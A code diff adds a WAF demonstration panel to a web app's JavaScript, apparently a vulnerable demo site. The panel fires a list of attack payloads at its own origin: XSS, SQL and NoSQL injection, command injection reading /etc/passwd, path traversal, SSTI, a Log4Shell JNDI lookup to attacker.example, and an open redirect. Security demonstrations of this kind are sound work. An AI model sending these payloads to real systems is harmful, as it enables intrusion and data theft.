@@ -146,7 +146,104 @@ async function dumpSecrets() {
   setOut($('#out-secrets'), pretty({ client_bundle: CLIENT_CONFIG, server_debug: data }), status);
 }
 
+/* ---------- 10. Live attack traffic demo ---------- */
+// Sends REAL malicious-looking requests to this origin so an inline WAF (AI-NGFW)
+// can block and record them. Some payloads are encoded so they actually arrive as
+// attack signatures rather than being sanitised by the URL parser.
+const ATTACKS = [
+  { label: 'Reflected XSS', path: '/api/search?q=' + encodeURIComponent('<script>alert(document.domain)</script>') },
+  { label: 'SQL injection', path: '/api/users?q=' + encodeURIComponent("' OR '1'='1") },
+  { label: 'Command injection', path: '/api/diagnostics?host=' + encodeURIComponent('127.0.0.1; cat /etc/passwd') },
+  { label: 'Path traversal', path: '/api/search?q=' + encodeURIComponent('../../../../etc/passwd') },
+  { label: 'SSTI', path: '/api/search?q=' + encodeURIComponent('{{7*7}}') },
+  { label: 'Log4Shell JNDI', path: '/api/search?q=' + encodeURIComponent('${jndi:ldap://attacker.example/a}') },
+  { label: 'NoSQL injection', path: '/api/users?username' + encodeURIComponent('[$ne]') + '=x' },
+  { label: 'Recon: .git config', path: '/.git/config' },
+  { label: 'Open redirect', path: '/api/redirect?to=' + encodeURIComponent('https://evil.example') },
+  { label: 'XSS: img onerror', path: '/api/search?q=' + encodeURIComponent('<img src=x onerror=alert(1)>') }
+];
+
+let attackRunning = false;
+
+async function fireAttack(attack) {
+  const started = performance.now();
+  try {
+    const res = await fetch(attack.path, { cache: 'no-store', redirect: 'manual' });
+    const ms = Math.round(performance.now() - started);
+    const wafBlocked = res.headers.get('x-ai-ngfw-blocked') === 'true';
+    const eventId = res.headers.get('x-ai-ngfw-event-id') || '';
+    const retryAfter = res.headers.get('retry-after') || '';
+    let status = String(res.status);
+    if (res.type === 'opaqueredirect') status = '302';
+    let verdict;
+    let cls;
+    if (res.status === 429) {
+      verdict = 'cooldown active' + (retryAfter ? ' · retry in ' + retryAfter + 's' : '');
+      cls = 'limited';
+    } else if (wafBlocked || res.status === 403) {
+      verdict = 'blocked by WAF';
+      cls = 'blocked';
+    } else if (status === '302') {
+      verdict = 'reached app (redirect)';
+      cls = 'ok';
+    } else {
+      verdict = 'reached app (allowed)';
+      cls = 'ok';
+    }
+    return { status, ms, verdict, cls, eventId };
+  } catch (err) {
+    return { status: 'ERR', ms: 0, verdict: 'failed: ' + err.message, cls: 'err', eventId: '' };
+  }
+}
+
+function sleep(ms) {
+  return new Promise((resolve) => {
+    const start = Date.now();
+    const id = setInterval(() => {
+      if (Date.now() - start >= ms) { clearInterval(id); resolve(); }
+    }, 40);
+  });
+}
+
+async function runAttackDemo(count) {
+  if (attackRunning) return;
+  attackRunning = true;
+  const out = $('#out-attack');
+  const summary = $('#attack-summary');
+  const buttons = [$('#btn-attack-burst'), $('#btn-attack-all')];
+  buttons.forEach((b) => { b.disabled = true; });
+  const list = ATTACKS.slice(0, count);
+  out.innerHTML = '<div class="attack-row head"><span>Attack</span><span>Status</span><span>Time</span><span>Verdict</span><span>WAF event ID</span></div>';
+  summary.textContent = 'sending ' + list.length + ' real attack requests…';
+  let blocked = 0;
+  let allowed = 0;
+  let limited = 0;
+
+  for (const attack of list) {
+    const r = await fireAttack(attack);
+    if (r.cls === 'blocked') blocked++;
+    else if (r.cls === 'limited') limited++;
+    else if (r.cls === 'ok') allowed++;
+    const row = document.createElement('div');
+    row.className = 'attack-row';
+    row.innerHTML =
+      `<span title="${attack.path}">${attack.label}</span>` +
+      `<span class="${r.cls}">${r.status}</span>` +
+      `<span>${r.ms} ms</span>` +
+      `<span class="${r.cls}">${r.verdict}</span>` +
+      `<span class="evt">${r.eventId || '—'}</span>`;
+    out.appendChild(row);
+    await sleep(250);
+  }
+
+  summary.textContent = `${blocked} blocked · ${limited} rate-limited · ${allowed} reached origin`;
+  attackRunning = false;
+  buttons.forEach((b) => { b.disabled = false; });
+}
+
 /* ---------- wire up ---------- */
+$('#btn-attack-burst').addEventListener('click', () => runAttackDemo(3));
+$('#btn-attack-all').addEventListener('click', () => runAttackDemo(ATTACKS.length));
 $('#btn-search').addEventListener('click', runSearch);
 $('#q').addEventListener('keydown', (e) => { if (e.key === 'Enter') runSearch(); });
 
